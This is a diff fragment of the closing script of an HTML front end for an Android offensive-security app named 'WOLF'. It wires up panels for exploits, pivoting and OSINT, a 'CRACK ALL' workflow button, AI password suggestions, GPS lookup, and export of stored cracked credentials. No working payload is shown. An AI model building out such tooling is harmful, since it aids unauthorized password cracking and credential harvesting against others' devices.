+          $("#aiResult").innerHTML = `<div class="result ok"><div class="title">🔍 AI ANALYSIS</div><div class="terminal-scroll">${escapeHtml(r.raw)}</div></div>`;
+        } else {
+          $("#aiResult").innerHTML = `<div class="result bad"><div class="title">❌ ${r.error || "API key required"}</div></div>`;
+        }
+      } catch (e) {}
+    });
+  }
+
+  // ============ AUTOMATION PANEL ============
+  function buildAutomationPanel() {
+    const html = `
+      <div class="card">
+        <h2><span class="num">1</span> WORKFLOWS</h2>
+        <p class="hint">Workflowهای خودکار برای اسکن دوره‌ای</p>
+        <div class="control-grid">
+          <button class="control-btn" onclick="toast('Workflow: Auto-Scan every 5 min','ok')">🔄 AUTO-SCAN</button>
+          <button class="control-btn" onclick="toast('Workflow: Crack all devices','ok')">🔓 CRACK ALL</button>
+          <button class="control-btn" onclick="toast('Workflow: Report generator','ok')">📊 REPORT</button>
+          <button class="control-btn" onclick="toast('Workflow: Alert on new device','ok')">🔔 ALERTS</button>
+        </div>
+        <div class="hint" style="margin-top:10px">برای پیاده‌سازی کامل، Schedule + Chain Actions</div>
+      </div>`;
+    return buildSimplePanel("automation", html, null);
+  }
+
+  // ============ OVERRIDE BUILD PANEL ============
+  const originalBuildPanel = window.__wolf.buildPanel;
+  window.__wolf.buildPanel = function(id) {
+    switch (id) {
+      case "remote": return buildRemotePanel();
+      case "websecurity": return buildWebSecurityPanel();
+      case "osint": return buildOSINTPanel();
+      case "lock": return buildLockPanel();
+      case "networkmap": return buildNetworkMapPanel();
+      case "monitoring": return buildMonitoringPanel();
+      case "backup": return buildBackupPanel();
+      case "exploit": return buildExploitPanel();
+      case "pivot": return buildPivotPanel();
+      case "ai": return buildAIPanel();
+      case "automation": return buildAutomationPanel();
+      default: return originalBuildPanel(id);
+    }
+  };
+
+  // ============ INIT ============
+  function init() {
+    initMatrix();
+    renderModuleGrid();
+    renderReports();
+    renderCredentials();
+    loadSettings();
+
+    $("#btnSaveAi")?.addEventListener("click", () => {
+      const key = $("#aiKey").value.trim();
+      const url = $("#aiUrl").value.trim();
+      const model = $("#aiModel").value.trim();
+      if (window.AIBridge) window.AIBridge.setConfig(key, url, model);
+      saveSettings();
+    });
+    $("#btnTestAi")?.addEventListener("click", () => {
+      if (window.AIBridge) {
+        toast("Testing AI...", "warn");
+        const r = JSON.parse(window.AIBridge.suggestPasswords("test"));
+        toast(r.success ? "AI works!" : "AI error: " + r.error, r.success ? "ok" : "bad");
+      }
+    });
+    $("#btnTestGps")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.LocationBridge.getCurrentLocation());
+        if (r.success) {
+          const addr = JSON.parse(window.LocationBridge.getAddressFromLocation(r.lat, r.lon));
+          toast("Location: " + (addr.city || "") + " — " + r.lat.toFixed(4) + "," + r.lon.toFixed(4), "ok");
+        } else toast("Error: " + r.error, "bad");
+      } catch (e) { toast("Error", "bad"); }
+    });
+    $("#btnExportJson")?.addEventListener("click", exportReportsJson);
+    $("#btnExportCsv")?.addEventListener("click", exportReportsCsv);
+    $("#btnClearReports")?.addEventListener("click", () => {
+      if (!confirm("Clear all reports?")) return;
+      localStorage.removeItem("wolf_reports");
+      renderReports();
+      toast("Cleared", "ok");
+    });
+    $("#btnExportCreds")?.addEventListener("click", () => {
+      const creds = JSON.parse(localStorage.getItem("wolf_credentials") || "{}");
+      const blob = new Blob([JSON.stringify(creds, null, 2)], { type: "application/json" });
+      const a = document.createElement("a");
+      a.href = URL.createObjectURL(blob);
+      a.download = "wolf-credentials-" + Date.now() + ".json";
+      a.click();
+    });
+    $("#btnClearCreds")?.addEventListener("click", () => {
+      if (!confirm("Clear credentials?")) return;
+      localStorage.removeItem("wolf_credentials");
+      renderCredentials();
+      toast("Cleared", "ok");
+    });
+    $("#btnClearWrong")?.addEventListener("click", () => {
+      if (window.AndroidBridge) {
+        window.AndroidBridge.clearWrongPasswords();
+        window.WOLFBrain?.resetWrong();
+        toast("Wrong list cleared", "ok");
+      }
+    });
+    $("#btnResetAll")?.addEventListener("click", () => {
+      if (!confirm("Reset ALL data?")) return;
+      localStorage.clear();
+      toast("Reset complete", "ok");
+      location.reload();
+    });
+
+    if (location.hash === "#settings") openModule("settings");
+    if (location.hash === "#reports") openModule("reports");
+  }
+
+  if (document.readyState === "loading") {
+    document.addEventListener("DOMContentLoaded", init);
+  } else {
+    init();
+  }
+
+  window.__wolfB2 = true;
+  console.log("WOLF Part B-2 loaded — 65 modules ready");
+})();
+</script>
+
+</body>
+</html>
